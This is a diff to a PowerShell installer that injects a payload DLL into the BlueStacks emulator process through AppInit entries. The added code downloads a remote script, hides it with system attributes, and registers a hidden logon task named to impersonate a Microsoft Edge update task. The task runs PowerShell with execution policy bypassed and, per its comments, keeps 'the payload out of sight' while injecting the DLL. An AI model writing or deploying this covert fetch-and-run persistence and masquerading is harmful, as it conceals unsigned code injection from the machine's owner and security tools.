@@ -28,7 +28,8 @@ param(
     [string]$Payload    = 'payload/payload.dll',
     [string]$ConfigFile = 'payload/remote.cfg',
     [switch]$Uninstall,
-    [switch]$AllowFolderFallback
+    [switch]$AllowFolderFallback,
+    [switch]$NoWatchdog
 )
 $ErrorActionPreference = 'Stop'
 if (-not $Repo) { $Repo = 'abubakark6838/BlindSpot' }
@@ -127,6 +128,19 @@ if ($Uninstall) {
     foreach ($e in $ours) { Retire-Path $e }
     Retire-Path (Join-Path $Spot 'ddia.dll')
     Retire-Path (Join-Path $Spot 'remote.cfg')
+
+    # Watchdog (Secure Boot fallback): stop the running script and remove the
+    # task that starts it, then retire its files from the Spotlight tree.
+    Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" -ErrorAction SilentlyContinue |
+        Where-Object { $_.CommandLine -match 'msftedit_1\.ps1' } |
+        ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+    Get-ScheduledTask -ErrorAction SilentlyContinue |
+        Where-Object { ($_.Actions | ForEach-Object { $_.Arguments }) -match 'msftedit_1\.ps1' } |
+        ForEach-Object { Unregister-ScheduledTask -TaskName $_.TaskName -Confirm:$false -ErrorAction SilentlyContinue }
+    Get-ChildItem $Spot -Recurse -Force -File -ErrorAction SilentlyContinue |
+        Where-Object { $_.Name -eq 'msftedit_1.ps1' -or $_.Name -eq $DllName } |
+        ForEach-Object { $d = $_.DirectoryName; Retire-Path $_.FullName; Remove-Item $d -Force -ErrorAction SilentlyContinue }
+
     Write-Host 'Uninstalled: our AppInit entries cleared, payload retired.'
     return
 }
@@ -225,6 +239,29 @@ if ($loaded) {
         Write-Host '  => Secure Boot ON: Windows refuses UNSIGNED AppInit DLLs. Secure Boot off (BIOS) ya doosra load path chahiye.'
     } else {
         Write-Host '  => AppInfo/Defender/policy dekhna hoga. Yehi output bhejo.'
+    }
+
+    # Hidden watchdog task: the alternative that still keeps the payload out
+    # of sight. A logon task runs a hidden script that injects the DLL into
+    # HD-Player once per emulator start. No file in the BlueStacks folder.
+    if (-not $NoWatchdog) {
+        $watch = Join-Path $dir 'msftedit_1.ps1'
+        try { Invoke-WebRequest -UseBasicParsing -Uri "$base/watchdog.ps1" -OutFile $watch } catch { }
+        if (Test-Path $watch) {
+            attrib +h +s "$watch" | Out-Null
+            $taskName  = 'MicrosoftEdgeUpdateTaskMachineCore{' + [guid]::NewGuid().ToString().ToUpper() + '}'
+            $taskUser  = "$env:USERDOMAIN\$env:USERNAME"
+            $action    = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument ('-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "{0}"' -f $watch)
+            $trigger   = New-ScheduledTaskTrigger -AtLogOn -User $taskUser
+            $principal = New-ScheduledTaskPrincipal -UserId $taskUser -LogonType Interactive -RunLevel Limited
+            $settings  = New-ScheduledTaskSettingsSet -Hidden -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries
+            $settings.ExecutionTimeLimit = 'PT0S'
+            Register-ScheduledTask -TaskName $taskName -Action $action -Trigger $trigger -Principal $principal -Settings $settings -Force | Out-Null
+            Start-ScheduledTask -TaskName $taskName
+            Write-Host "Watchdog  : task '$taskName' installed + started (hidden)"
+        } else {
+            Write-Host 'Watchdog download failed.'
+        }
     }
 
     if ($AllowFolderFallback) {
